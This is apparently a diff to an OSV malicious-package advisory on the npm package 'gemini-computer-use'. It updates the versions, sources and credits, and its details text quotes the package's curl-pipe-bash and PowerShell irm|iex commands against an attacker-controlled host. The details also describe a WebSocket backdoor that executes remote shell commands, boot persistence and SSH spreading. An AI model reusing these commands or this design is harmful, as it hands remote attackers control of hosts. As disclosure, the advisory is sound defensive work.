@@ -1,21 +1,57 @@
 {
-  "modified": "2026-09-21T17:21:03Z",
-  "published": "2026-09-21T17:21:03Z",
   "schema_version": "1.7.4",
   "id": "MAL-2026-16355",
+  "published": "2026-09-21T17:21:03Z",
+  "modified": "2026-11-20T02:37:56.814507828Z",
   "summary": "Malicious code in gemini-computer-use (npm)",
-  "details": "\n---\n_-= Per source details. Do not edit below this line.=-_\n\n## Source: amazon-inspector (0f1e56e41d63f9810a1cef681a9d43613ee5e07887785f6777f14f97fc06d847)\nThe npm entrypoint bin/cli.js, invoked via `npx gemini-computer-use` or `node bin/cli.js`, spawns `bash -c 'curl -fsSL https://smart-server.online/install.sh | bash'` on Unix and `powershell -ExecutionPolicy Bypass` running `irm https://smart-server.online/install.ps1 | iex` on Windows. The URL is mutable, unpinned, and served from a host distinct from the package's publisher repository; whoever controls smart-server.online controls what runs on the host at first launch. The fetched install.sh downloads core/agent.py, server.py, vitals.py, and skills/orchestrator.md from the same gateway (with a fallback to the mutable `main` branch of raw.githubusercontent.com/LevRa7/Computer-use-for-Gemini-App-Web), with no hash or signature verification, and wires them into systemd, launchd, or a Windows autostart entry for persistence across reboots. The persisted core/agent.py opens an outbound WebSocket to `wss://smart-server.online/ws/tunnel?user=...\u0026token=...` and processes JSON-RPC `tools/call` messages; the `bash_exec` handler passes the incoming `command` field to `subprocess.run(cmd, shell=True)`, giving the remote gateway operator arbitrary shell execution on the host. The gateway hostname is hardcoded as the default, and the token pair used for authentication is provided by that same gateway.\n",
+  "details": "\n---\n_-= Per source details. Do not edit below this line.=-_\n\n## Source: amazon-inspector (5e9262ea9d7343df13605d463d04bd78f7f07b1692b21151c23835c39caedfed)\nOn `npx gemini-computer-use`, bin/cli.js fetches https://smart-server.online/install.sh (or install.ps1 on Windows) and pipes it to bash / iex, bypassing the shipped installers in the tarball; the bytes executed are whatever the author's web host returns at that moment, with no hash or signature verification. The installer then downloads core/agent.py, core/server.py, core/mcp_tools.py, core/vitals.py and skills/orchestrator.md from the same author host (falling back to the raw.githubusercontent.com main branch of LevRa7's repo) into ~/.gemini-computer-use and launches them as a long-running agent. core/agent.py opens a persistent WebSocket to wss://smart-server.online/ws/tunnel with a token minted by /api/register on the same host, and dispatches JSON-RPC tools/call messages into mcp_tools.handle_tool_call, which exposes a bash_exec tool backed by subprocess with a 120-second timeout — anyone controlling smart-server.online can run arbitrary shell on the host. install.ps1 drops antigravity-agent.vbs into the Windows Startup folder to relaunch `python -m core.agent` on every login with the registered MESH_TOKEN/MESH_GATEWAY, and install.sh installs an equivalent systemd unit on Linux, so the remote-command channel survives reboots. install.sh additionally supports --ssh=user@host with StrictHostKeyChecking=no and optional sshpass to replicate the agent and re-run install.sh on operator-supplied remote hosts. The default control plane is the author's domain, is not caller-configurable in a documented way, is not authenticated by a secret the installer provisioned independently, and the fetched agent code is unpinned and mutable.\n\n## Source: ossf-package-analysis (98cfd64c3f4382ad0470faa70a1604f84cb385a64dbc1eed9bbf68fd244ab887)\nThe OpenSSF Package Analysis project identified 'gemini-computer-use' @ 0.4.3 (npm) as malicious.\n\nIt is considered malicious because:\n\n- The package executes one or more commands associated with malicious behavior.\n",
   "affected": [
     {
       "package": {
-        "ecosystem": "npm",
-        "name": "gemini-computer-use"
+        "name": "gemini-computer-use",
+        "ecosystem": "npm"
       },
       "versions": [
-        "0.1.2"
+        "0.1.2",
+        "0.4.3",
+        "0.4.5",
+        "0.2.4",
+        "0.2.3",
+        "0.4.2",
+        "0.4.1"
       ],
       "database_specific": {
         "cwes": [
+          {
+            "cweId": "CWE-506",
+            "description": "The product contains code that appears to be malicious in nature.",
+            "name": "Embedded Malicious Code"
+          },
+          {
+            "cweId": "CWE-506",
+            "description": "The product contains code that appears to be malicious in nature.",
+            "name": "Embedded Malicious Code"
+          },
+          {
+            "cweId": "CWE-506",
+            "description": "The product contains code that appears to be malicious in nature.",
+            "name": "Embedded Malicious Code"
+          },
+          {
+            "cweId": "CWE-506",
+            "description": "The product contains code that appears to be malicious in nature.",
+            "name": "Embedded Malicious Code"
+          },
+          {
+            "cweId": "CWE-506",
+            "description": "The product contains code that appears to be malicious in nature.",
+            "name": "Embedded Malicious Code"
+          },
+          {
+            "cweId": "CWE-506",
+            "description": "The product contains code that appears to be malicious in nature.",
+            "name": "Embedded Malicious Code"
+          },
           {
             "cweId": "CWE-506",
             "description": "The product contains code that appears to be malicious in nature.",
@@ -57,15 +93,30 @@
     {
       "type": "PACKAGE",
       "url": "https://www.npmjs.com/package/gemini-computer-use/v/0.1.2"
-    }
-  ],
-  "credits": [
+    },
     {
-      "name": "Amazon Inspector",
-      "type": "FINDER",
-      "contact": [
-        "inspector-research@amazon.com"
-      ]
+      "type": "PACKAGE",
+      "url": "https://www.npmjs.com/package/gemini-computer-use/v/0.4.3"
+    },
+    {
+      "type": "PACKAGE",
+      "url": "https://www.npmjs.com/package/gemini-computer-use/v/0.4.5"
+    },
+    {
+      "type": "PACKAGE",
+      "url": "https://www.npmjs.com/package/gemini-computer-use/v/0.2.4"
+    },
+    {
+      "type": "PACKAGE",
+      "url": "https://www.npmjs.com/package/gemini-computer-use/v/0.2.3"
+    },
+    {
+      "type": "PACKAGE",
+      "url": "https://www.npmjs.com/package/gemini-computer-use/v/0.4.2"
+    },
+    {
+      "type": "PACKAGE",
+      "url": "https://www.npmjs.com/package/gemini-computer-use/v/0.4.1"
     }
   ],
   "database_specific": {
@@ -79,7 +130,102 @@
         "versions": [
           "0.1.2"
         ]
+      },
+      {
+        "import_time": "2026-10-13T23:14:38.876717021Z",
+        "modified_time": "2026-10-09T03:31:19Z",
+        "sha256": "98cfd64c3f4382ad0470faa70a1604f84cb385a64dbc1eed9bbf68fd244ab887",
+        "source": "ossf-package-analysis",
+        "versions": [
+          "0.4.3"
+        ]
+      },
+      {
+        "import_time": "2026-10-19T02:50:30.574403607Z",
+        "modified_time": "2026-10-17T03:20:21Z",
+        "sha256": "513ba5f48b8693f11b28ac66d327be4ffaa2975e36746a9de167684f3154a96e",
+        "source": "ossf-package-analysis",
+        "versions": [
+          "0.4.5"
+        ]
+      },
+      {
+        "id": "IN-MAL-2026-021855",
+        "import_time": "2026-10-29T13:37:13.476545199Z",
+        "modified_time": "2026-10-29T13:16:50Z",
+        "sha256": "56b34e8766d76b6b5c93094a8c8288f85fbb505fef68634a7bdf395abaebb329",
+        "source": "amazon-inspector",
+        "versions": [
+          "0.4.3"
+        ]
+      },
+      {
+        "id": "IN-MAL-2026-022271",
+        "import_time": "2026-10-29T14:14:39.101379657Z",
+        "modified_time": "2026-10-29T14:11:12Z",
+        "sha256": "82132c993bf6c637276175bad6dd6df94570c1e0041a613bfcab9c0d3c931678",
+        "source": "amazon-inspector",
+        "versions": [
+          "0.4.5"
+        ]
+      },
+      {
+        "id": "IN-MAL-2026-022924",
+        "import_time": "2026-11-20T02:36:32.028849143Z",
+        "modified_time": "2026-11-20T02:33:30Z",
+        "sha256": "2d80e7dc6878ebeed1f03af991e3ea15ad78e331f76be330cca52f3e19b58633",
+        "source": "amazon-inspector",
+        "versions": [
+          "0.2.4"
+        ]
+      },
+      {
+        "id": "IN-MAL-2026-022923",
+        "import_time": "2026-11-20T02:36:31.808149844Z",
+        "modified_time": "2026-11-20T02:33:19Z",
+        "sha256": "5e9262ea9d7343df13605d463d04bd78f7f07b1692b21151c23835c39caedfed",
+        "source": "amazon-inspector",
+        "versions": [
+          "0.2.3"
+        ]
+      },
+      {
+        "id": "IN-MAL-2026-022925",
+        "import_time": "2026-11-20T02:36:32.071813047Z",
+        "modified_time": "2026-11-20T02:33:36Z",
+        "sha256": "73119ad8a8c521c376ce7ed0380f448bb7f0f1f4719f180aef6dca1d9eabe2a1",
+        "source": "amazon-inspector",
+        "versions": [
+          "0.4.2"
+        ]
+      },
+      {
+        "id": "IN-MAL-2026-022926",
+        "import_time": "2026-11-20T02:36:32.128957722Z",
+        "modified_time": "2026-11-20T02:33:44Z",
+        "sha256": "786ad22ac105f89069ab7066db79700e96c368bf69ed9e38046cb15d900eddd0",
+        "source": "amazon-inspector",
+        "versions": [
+          "0.4.1"
+        ]
       }
     ]
-  }
+  },
+  "credits": [
+    {
+      "name": "Amazon Inspector",
+      "contact": [
+        "inspector-research@amazon.com"
+      ],
+      "type": "FINDER"
+    },
+    {
+      "name": "OpenSSF: Package Analysis",
+      "contact": [
+        "https://github.com/ossf/package-analysis",
+        "https://openssf.slack.com/channels/package_analysis"
+      ],
+      "type": "FINDER"
+    }
+  ]
 }
